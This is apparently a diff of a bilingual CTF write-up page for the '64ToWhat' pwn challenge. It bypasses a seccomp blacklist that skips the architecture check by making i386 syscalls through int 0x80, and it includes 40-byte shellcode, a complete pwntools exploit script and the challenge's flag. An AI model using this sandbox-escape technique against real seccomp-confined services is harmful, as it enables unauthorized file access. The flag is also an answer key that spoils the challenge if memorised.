+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>POST<span class="w"> </span>/api/v1/container<span class="w"> </span><span class="s1">&#39;{&quot;challenge_id&quot;:90}&#39;</span>
+python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>GET<span class="w"> </span><span class="s1">&#39;/api/v1/docker_status?challenge_id=90&#39;</span></code></pre></div>
+<p>La réponse indique <code>host</code>, <code>port: 443</code>, <code>conn_type: tcp</code>. Le port 443 est en pratique exposé en TLS : on s&rsquo;y connecte avec <code>ncat --ssl-verify &lt;host&gt; 443</code> ou avec pwntools via <code>remote(host, 443, ssl=True)</code>.</p>
+<p>Avec un <code>flag.txt</code> factice en local :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py local
 Shellcode: shellmates{LOCAL_64}</code></pre></div>
-<p>Test contre l&rsquo;instance Docker (TLS sur le port 443) :</p>
+<p>Contre l&rsquo;instance Docker (TLS sur le port 443) :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443 tls
 ...
 Shellcode: shellmates{r3tf_t0_0x23_0ld_sch00l_sysc4lls}</code></pre></div>
-<h2 id="6-erreurs-classiques-et-lecons">6. Erreurs classiques et leçons</h2>
-<ul>
-<li><strong>Écrire du shellcode 64 bits classique</strong> (<code>syscall</code> avec <code>rax=2</code> pour
-  <code>open</code>) : il est tué immédiatement par le filtre (<code>SECCOMP_RET_KILL_PROCESS</code>).</li>
-<li><strong>Mettre <code>"flag.txt"</code> sur la pile</strong> : en <code>int 0x80</code>, le pointeur est
-  tronqué à 32 bits, or la pile est vers <code>0x7fff...</code> → adresse invalide. Il
-  faut placer la chaîne dans la page de code à <code>0x40404000</code>.</li>
-<li><strong>Oublier le NUL final</strong> : ici la page mmap est zéro-initialisée, donc
-  l&rsquo;octet à l&rsquo;offset 40 est déjà 0. Si on envoyait moins de 40 octets ou si
-  la chaîne n&rsquo;était pas à la fin, il faudrait l&rsquo;inclure.</li>
-<li><strong>Dépasser 40 octets</strong> : <code>read(0, code, 0x28)</code> ne lit que 40 octets ; le
-  shellcode doit tenir exactement dans ce budget (d&rsquo;où l&rsquo;utilisation de
-  <code>sendfile</code> plus compact que <code>read</code> + <code>write</code>, et de <code>push imm8; pop</code> pour
-  charger les petits numéros).</li>
-<li><strong>Oublier TLS</strong> : <code>conn_type: tcp</code> avec le port 443 signifie en pratique
-  TLS ; sans <code>--ssl-verify</code> / <code>ssl=True</code>, on ne reçoit rien d&rsquo;exploitable.</li>
-<li><strong>Leçon sécurité</strong> : un filtre seccomp doit vérifier <code>seccomp_data.arch</code>
-  et bloquer l&rsquo;ABI 32 bits (<code>int 0x80</code>) s&rsquo;il ne veut autoriser que du 64 bits,
-  ou utiliser une liste blanche plutôt qu&rsquo;une liste noire. Ici la liste noire
-  des numéros x86_64 est contournée par les numéros i386.</li>
-</ul>
-<p>Flag final :</p>
+<h2 id="le-flag">Le flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r3tf_t0_0x23_0ld_sch00l_sysc4lls}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p><em>One shellcode to rule them all.</em><br>
+<em>The flag is in <code>flag.txt</code>.</em></p>
+</blockquote>
+<p>The challenge runs on a Docker instance launched through the API (<code>challenge_id: 90</code>). Once the instance was up, it gave us the host <code>imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443</code> with <code>conn_type: tcp</code>, and the <code>dist.zip</code> archive contained <code>main.c</code> along with the <code>chall</code> binary. The program reads 40 bytes of shellcode, installs a seccomp filter, then jumps into our code. The goal: read <code>flag.txt</code> while the usual system calls are blocked.</p>
+<h2 id="en-one-rwx-page-and-forty-bytes">One RWX page and forty bytes</h2>
+<p>The binary&rsquo;s code is short and to the point:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="cp">#define CODE    0x40404000</span>
+<span class="cp">#define PAGE    0x1000</span>
+<span class="cp">#define SC_SIZE 0x28</span>
+
+<span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">code</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">mmap</span><span class="p">((</span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="p">)</span><span class="n">CODE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE</span><span class="p">,</span><span class="w"> </span><span class="n">PROT_READ</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">PROT_WRITE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">PROT_EXEC</span><span class="p">,</span>
+<span class="w">                           </span><span class="n">MAP_PRIVATE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MAP_ANONYMOUS</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MAP_FIXED</span><span class="p">,</span><span class="w"> </span><span class="mi">-1</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="n">printf</span><span class="p">(</span><span class="s">&quot;Shellcode: &quot;</span><span class="p">);</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">code</span><span class="p">,</span><span class="w"> </span><span class="n">SC_SIZE</span><span class="p">)</span><span class="w"> </span><span class="o">&lt;=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="n">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+
+<span class="n">sandbox</span><span class="p">();</span>
+<span class="p">((</span><span class="kt">void</span><span class="w"> </span><span class="p">(</span><span class="o">*</span><span class="p">)(</span><span class="kt">void</span><span class="p">))</span><span class="n">code</span><span class="p">)();</span></code></pre></div>
+<p>Three things matter here: the code page is mapped RWX at the fixed address <code>0x40404000</code>, we get at most <code>0x28</code> = <strong>40 bytes</strong> of shellcode, and the seccomp filter kicks in just before execution jumps into the page.</p>
+<h2 id="en-a-seccomp-filter-that-only-looks-at-the-syscall-number">A seccomp filter that only looks at the syscall number</h2>
+<p>The filter builds a blacklist of syscall numbers:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">struct</span><span class="w"> </span><span class="nc">sock_filter</span><span class="w"> </span><span class="n">filter</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_LD</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_W</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_ABS</span><span class="p">,</span><span class="w"> </span><span class="n">offsetof</span><span class="p">(</span><span class="k">struct</span><span class="w"> </span><span class="nc">seccomp_data</span><span class="p">,</span><span class="w"> </span><span class="n">nr</span><span class="p">)),</span>
+<span class="w">    </span><span class="n">BPF_JUMP</span><span class="p">(</span><span class="n">BPF_JMP</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_JGE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="mh">0x40000000</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">),</span><span class="w">   </span><span class="cm">/* no x32 ABI */</span>
+<span class="w">    </span><span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_RET</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">SECCOMP_RET_KILL_PROCESS</span><span class="p">),</span>
+<span class="w">    </span><span class="n">DENY</span><span class="p">(</span><span class="mi">0</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">17</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">19</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">295</span><span class="p">),</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="c1">// read, pread64, readv, ...</span>
+<span class="w">    </span><span class="n">DENY</span><span class="p">(</span><span class="mi">2</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">257</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">437</span><span class="p">),</span><span class="w"> </span><span class="p">...</span><span class="w">          </span><span class="c1">// open, openat, openat2, ...</span>
+<span class="w">    </span><span class="n">DENY</span><span class="p">(</span><span class="mi">59</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">322</span><span class="p">),</span><span class="w"> </span><span class="p">...</span><span class="w">                    </span><span class="c1">// execve, execveat</span>
+<span class="w">    </span><span class="n">DENY</span><span class="p">(</span><span class="mi">56</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">435</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">57</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">58</span><span class="p">),</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="c1">// clone, fork, vfork</span>
+<span class="w">    </span><span class="n">DENY</span><span class="p">(</span><span class="mi">101</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">157</span><span class="p">),</span><span class="w"> </span><span class="n">DENY</span><span class="p">(</span><span class="mi">158</span><span class="p">),</span><span class="w"> </span><span class="p">...</span><span class="w">        </span><span class="c1">// ptrace, prctl, arch_prctl</span>
+<span class="w">    </span><span class="p">...</span>
+<span class="w">    </span><span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_RET</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">SECCOMP_RET_ALLOW</span><span class="p">),</span>
+<span class="p">};</span></code></pre></div>
+<p>The <code>DENY(n)</code> macro expands to a comparison followed by an immediate return:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">BPF_JUMP</span><span class="p">(</span><span class="n">BPF_JMP</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_JEQ</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">nr</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">),</span>
+<span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_RET</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">SECCOMP_RET_KILL_PROCESS</span><span class="p">)</span></code></pre></div>
+<p>In other words, if the syscall number equals <code>nr</code>, we jump to <code>KILL_PROCESS</code>; otherwise we skip the next line and keep going. The filter:</p>
+<ol>
+<li>loads <code>seccomp_data.nr</code>;</li>
+<li>kills if <code>nr &gt;= 0x40000000</code> (blocking the x32 ABI, which uses that bit);</li>
+<li>kills on a list of x86_64 syscall numbers (<code>read=0</code>, <code>open=2</code>, <code>execve=59</code>, etc.);</li>
+<li>allows everything else with <code>SECCOMP_RET_ALLOW</code>.</li>
+</ol>
+<p>The weakness is clear: <strong>the filter never checks <code>seccomp_data.arch</code></strong> and only lists <strong>x86_64</strong> ABI numbers. The rest of the syscall table is wide open.</p>
+<h2 id="en-switching-to-the-i386-abi-with-int-0x80">Switching to the i386 ABI with <code>int 0x80</code></h2>
+<p>From a 64-bit process, the <code>int 0x80</code> instruction triggers the legacy <strong>i386 32-bit</strong> syscall mechanism. The kernel then uses the 32-bit syscall table, and <code>seccomp_data.nr</code> contains that 32-bit number. Those numbers differ completely from the x86_64 ones:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Wanted call</th>
+<th>x86_64 number (blocked?)</th>
+<th>i386 number (<code>int 0x80</code>)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>open</code></td>
+<td>2 (blocked)</td>
+<td><strong>5</strong> (allowed: <code>fstat</code> on x86_64)</td>
+</tr>
+<tr>
+<td><code>read</code></td>
+<td>0 (blocked)</td>
+<td><strong>3</strong> (allowed: <code>close</code> on x86_64)</td>
+</tr>
+<tr>
+<td><code>write</code></td>
+<td>1 (allowed)</td>
+<td><strong>4</strong> (allowed: <code>stat</code> on x86_64)</td>
+</tr>
+<tr>
+<td><code>sendfile</code></td>
+<td>40 (allowed)</td>
+<td><strong>187</strong> (allowed)</td>
+</tr>
+</tbody>
+</table></div>
+<p>The <code>nr &gt;= 0x40000000</code> check is no obstacle (5, 3, and 187 are small), and none of these numbers appears in any <code>DENY(...)</code>. So we can open and read the file through <code>int 0x80</code>.</p>
+<p>One size constraint remains: under the i386 ABI, arguments are 32-bit registers (<code>ebx</code>, <code>ecx</code>, <code>edx</code>, <code>esi</code>). Stack addresses (<code>0x7fff...</code>) and libc addresses do not fit in 32 bits and would get truncated. Fortunately, our code page sits at <code>0x40404000</code>, a valid 32-bit address mapped read/write/execute. We can therefore store the string <code>"flag.txt"</code> there at offset 32, i.e. <code>0x40404020</code>.</p>
+<h2 id="en-building-the-shellcode-byte-by-byte">Building the shellcode byte by byte</h2>
+<p>The budget is exactly 40 bytes, string included. We use 32 bytes for code and 8 bytes for <code>"flag.txt"</code> at offset 32. Since the page is mapped anonymously, it is zero-filled: the byte right after our 40 bytes is already <code>0</code>, so the string is NUL-terminated without us having to send it.</p>
+<div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="c1">; --- open(&quot;flag.txt&quot;, O_RDONLY) via i386 ---</span>
+<span class="nf">push</span><span class="w"> </span><span class="mi">5</span>
+<span class="nf">pop</span><span class="w">  </span><span class="no">rax</span><span class="w">              </span><span class="c1">; eax = 5 (i386 SYS_open)</span>
+<span class="nf">mov</span><span class="w">  </span><span class="no">ebx</span><span class="p">,</span><span class="w"> </span><span class="mi">0x40404020</span><span class="w">  </span><span class="c1">; pointer to &quot;flag.txt&quot;</span>
+<span class="nf">xor</span><span class="w">  </span><span class="no">ecx</span><span class="p">,</span><span class="w"> </span><span class="no">ecx</span><span class="w">         </span><span class="c1">; flags = O_RDONLY</span>
+<span class="nf">xor</span><span class="w">  </span><span class="no">edx</span><span class="p">,</span><span class="w"> </span><span class="no">edx</span><span class="w">         </span><span class="c1">; mode = 0</span>
+<span class="nf">int</span><span class="w">  </span><span class="mi">0x80</span><span class="w">             </span><span class="c1">; eax = fd</span>
+
+<span class="c1">; --- sendfile(1, fd, NULL, 0x100) via i386 ---</span>
+<span class="nf">mov</span><span class="w">  </span><span class="no">ecx</span><span class="p">,</span><span class="w"> </span><span class="no">eax</span><span class="w">         </span><span class="c1">; ecx = input fd</span>
+<span class="nf">push</span><span class="w"> </span><span class="mi">1</span>
+<span class="nf">pop</span><span class="w">  </span><span class="no">rbx</span><span class="w">              </span><span class="c1">; ebx = 1 (stdout)</span>
+<span class="nf">xor</span><span class="w">  </span><span class="no">edx</span><span class="p">,</span><span class="w"> </span><span class="no">edx</span><span class="w">         </span><span class="c1">; offset = NULL (use the file position)</span>
+<span class="nf">mov</span><span class="w">  </span><span class="no">esi</span><span class="p">,</span><span class="w"> </span><span class="mi">0x100</span><span class="w">       </span><span class="c1">; count = 256 bytes</span>
+<span class="nf">xor</span><span class="w">  </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="no">eax</span>
+<span class="nf">mov</span><span class="w">  </span><span class="no">al</span><span class="p">,</span><span class="w"> </span><span class="mi">0xbb</span><span class="w">         </span><span class="c1">; eax = 187 (i386 SYS_sendfile)</span>
+<span class="nf">int</span><span class="w">  </span><span class="mi">0x80</span>
+
+<span class="c1">; --- data at offset 32 (0x40404020) ---</span>
+<span class="nf">db</span><span class="w"> </span><span class="err">&quot;</span><span class="no">flag.txt</span><span class="err">&quot;</span></code></pre></div>
+<p>The byte count works out exactly:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Instruction</th>
+<th>Bytes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>push 5; pop rax</code></td>
+<td>3</td>
+</tr>
+<tr>
+<td><code>mov ebx, 0x40404020</code></td>
+<td>5</td>
+</tr>
+<tr>
+<td><code>xor ecx, ecx</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>xor edx, edx</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>int 0x80</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>mov ecx, eax</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>push 1; pop rbx</code></td>
+<td>3</td>
+</tr>
+<tr>
+<td><code>xor edx, edx</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>mov esi, 0x100</code></td>
+<td>5</td>
+</tr>
+<tr>
+<td><code>xor eax, eax; mov al, 0xbb</code></td>
+<td>4</td>
+</tr>
+<tr>
+<td><code>int 0x80</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td><strong>Code total</strong></td>
+<td><strong>32</strong></td>
+</tr>
+<tr>
+<td><code>"flag.txt"</code></td>
+<td>8</td>
+</tr>
+<tr>
+<td><strong>Total</strong></td>
+<td><strong>40</strong></td>
+</tr>
+</tbody>
+</table></div>
+<p>After <code>sendfile</code>, execution continues into the bytes of <code>"flag.txt"</code> and the program crashes (SIGSEGV), but that does not matter: <code>stdout</code> is unbuffered (<code>setvbuf(stdout, NULL, _IONBF, 0)</code>) and the flag has already been sent.</p>
+<h2 id="en-the-complete-script">The complete script</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">Exploit 64ToWhat (pwn, BSides Algiers 2k26) — contournement seccomp par int 0x80.</span>
+
+<span class="sd">Le filtre seccomp blackliste les numéros de syscall x86_64 (open=2, read=0, ...)</span>
+<span class="sd">mais ne vérifie pas seccomp_data.arch. En passant par l&#39;ABI 32 bits (int 0x80),</span>
+<span class="sd">open devient 5, read devient 3, sendfile devient 187 : aucun n&#39;est bloqué.</span>
+
+<span class="sd">Usage:</span>
+<span class="sd">  python3 solve.py local</span>
+<span class="sd">  python3 solve.py &lt;host&gt;:443 tls</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="c1"># Page RWX à 0x40404000 (CODE). Le code fait 32 octets et &quot;flag.txt&quot; est placé</span>
+<span class="c1"># à l&#39;offset 32 (0x40404020), soit 40 octets au total (SC_SIZE).</span>
+<span class="n">sc</span>  <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x05\x58</span><span class="s1">&#39;</span>                 <span class="c1"># push 5; pop rax           (i386 SYS_open = 5)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbb\x20\x40\x40\x40</span><span class="s1">&#39;</span>         <span class="c1"># mov ebx, 0x40404020       (&quot;flag.txt&quot;)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc9</span><span class="s1">&#39;</span>                     <span class="c1"># xor ecx, ecx              (O_RDONLY)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xd2</span><span class="s1">&#39;</span>                     <span class="c1"># xor edx, edx</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80                  open()</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x89\xc1</span><span class="s1">&#39;</span>                     <span class="c1"># mov ecx, eax              (fd)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x01\x5b</span><span class="s1">&#39;</span>                 <span class="c1"># push 1; pop rbx           (stdout)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xd2</span><span class="s1">&#39;</span>                     <span class="c1"># xor edx, edx              (offset = NULL)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbe\x00\x01\x00\x00</span><span class="s1">&#39;</span>         <span class="c1"># mov esi, 0x100            (count)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc0\xb0\xbb</span><span class="s1">&#39;</span>             <span class="c1"># xor eax, eax; mov al, 0xbb (i386 SYS_sendfile = 187)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80                  sendfile()</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span>                      <span class="c1"># offset 32 -&gt; 0x40404020</span>
+<span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span> <span class="o">==</span> <span class="mi">40</span><span class="p">,</span> <span class="nb">len</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">target</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s1">&#39;local&#39;</span>
+    <span class="n">tls</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">2</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span> <span class="o">==</span> <span class="s1">&#39;tls&#39;</span>
+    <span class="k">if</span> <span class="n">target</span> <span class="o">==</span> <span class="s1">&#39;local&#39;</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;./chall&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">host</span><span class="p">,</span> <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">rsplit</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+        <span class="c1"># L&#39;instance Docker expose du TLS sur le port 443 (conn_type tcp).</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="nb">int</span><span class="p">(</span><span class="n">port</span><span class="p">),</span> <span class="n">ssl</span><span class="o">=</span><span class="n">tls</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">stdout</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="n">data</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="en-local-test-and-remote-instance">Local test and remote instance</h2>
+<p>For the Docker instance, we first have to launch it:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>POST<span class="w"> </span>/api/v1/container<span class="w"> </span><span class="s1">&#39;{&quot;challenge_id&quot;:90}&#39;</span>
+python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>GET<span class="w"> </span><span class="s1">&#39;/api/v1/docker_status?challenge_id=90&#39;</span></code></pre></div>
+<p>The response reports <code>host</code>, <code>port: 443</code>, <code>conn_type: tcp</code>. In practice port 443 speaks TLS: connect with <code>ncat --ssl-verify &lt;host&gt; 443</code> or with pwntools via <code>remote(host, 443, ssl=True)</code>.</p>
+<p>With a dummy <code>flag.txt</code> locally:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py local
+Shellcode: shellmates{LOCAL_64}</code></pre></div>
+<p>Against the Docker instance (TLS on port 443):</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443 tls
+...
+Shellcode: shellmates{r3tf_t0_0x23_0ld_sch00l_sysc4lls}</code></pre></div>
+<h2 id="en-the-flag">The flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r3tf_t0_0x23_0ld_sch00l_sysc4lls}</code></pre></div>
       </div>
 
